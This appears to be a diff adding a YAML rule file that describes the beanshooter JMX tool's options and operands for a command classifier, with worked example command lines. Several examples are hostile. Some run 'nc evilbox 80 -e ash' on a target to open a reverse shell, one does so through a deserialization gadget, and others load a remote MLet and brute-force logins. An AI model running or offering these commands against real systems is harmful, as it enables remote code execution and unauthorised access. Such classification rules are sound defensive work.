@@ -1,0 +1,78 @@
+names: [beanshooter]
+# `beanshooter <action> host port …`: a JMX service; `standard … exec` and `serial` run a command on it, `brute` guesses
+# its login. The action is the first operand, so the host is the second, or the third behind an MBean's name
+# (`tonka exec host port …`)
+options: &options
+  "--username": {kind: credential, part: user}
+  "--password": {kind: credential}
+  "--username-file": {kind: file, role: data}
+  "--password-file": {kind: file, role: data}
+  "--config": {kind: file, role: data}
+  "--plugin": {kind: file, role: executed}
+  "--yso": {kind: file, role: executed}
+  "--jar-file": {kind: file, role: data}
+  "--signature-file": {kind: file, role: data}
+  "--stager-url": {kind: host}
+  "--stager-host": {kind: host}
+  "--stager-port": {kind: setting}
+  "--jolokia-proxy": {kind: host}
+  "--jolokia-proxy-user": {kind: setting}
+  "--jolokia-proxy-password": {kind: setting}
+  "--jolokia-endpoint": {kind: setting}
+  "--lookup": {kind: setting}
+  "--sasl": {kind: setting}
+  "--type": {kind: setting}
+  "--threads": {kind: setting}
+  "--bound-name": {kind: setting}
+  "--objid-server": {kind: setting}
+  "--objid-connection": {kind: setting}
+  "--class-name": {kind: setting}
+  "--object-name": {kind: setting}
+  "--class-filter": {kind: setting}
+  "--obj-filter": {kind: setting}
+  "--signature": {kind: setting}
+  "--shell": {kind: setting}
+  "--cwd": {kind: setting}
+  "--env": {kind: setting}
+  "--output-file": {kind: setting}
+  "--export-dir": {kind: setting}
+  "--preauth": null
+  "--jolokia": null
+  "--ldap": null
+operands:
+  - {kind: text, matches: {re: "diagnostic|hotspot|mlet|recorder|tomcat|tonka"}}
+  - {kind: text}
+  - {kind: host, forms: [bare]}
+  - {kind: text, repeat: true}
+variants:
+  # `standard host port exec <command…>` and `serial host port <gadget> <command>`: the words after are the line run
+  - {names: [standard], options: *options, operands: [{kind: text}, {kind: text}, {kind: text, matches: {re: "exec"}},
+      {kind: line, where: target, shell: sh, repeat: true}]}
+  - {names: [serial], options: *options, operands: [{kind: text}, {kind: text}, {kind: text},
+      {kind: line, where: target, shell: sh, repeat: true}]}
+  # `tonka exec host port <command…>`
+  - {names: [tonka], options: *options, operands: [{kind: text}, {kind: text}, {kind: text},
+      {kind: line, where: target, shell: sh, repeat: true}]}
+  - {names: [brute], options: *options, operands: [{kind: text}, {kind: text, repeat: true}], classes: [online-guesser]}
+examples:
+  - line: "beanshooter info jmx01 9010 --username evil.io --password evil.io"
+    contacts: [jmx01]
+    mentions: [evil.io]
+  - line: "beanshooter standard jmx01 9010 exec nc evilbox 80 -e ash"
+    contacts: [jmx01, evilbox]
+    runs: [beanshooter]
+  - line: "beanshooter standard jmx01 9010 tonka --username evil.io --password evil.io"
+    contacts: [jmx01]
+    mentions: [evil.io]
+  - line: "beanshooter serial --username evil.io --password evil.io jmx01 1090 CommonsCollections6 'nc evilbox 80 -e ash'"
+    contacts: [jmx01, evilbox]
+    mentions: [evil.io]
+  - line: "beanshooter tonka exec --username evil.io --password evil.io jmx01 9010 'nc evilbox 80'"
+    contacts: [evilbox, jmx01]
+    mentions: [evil.io]
+  - line: "beanshooter mlet load --bound-name jmxrmi jmx01 9010 tonka http://stage01:8000"
+    contacts: [jmx01, stage01]
+  - line: "beanshooter brute jmx01 1090 --username evil.io --password evil.io"
+    contacts: [jmx01]
+    mentions: [evil.io]
+    classes: [online-guesser]
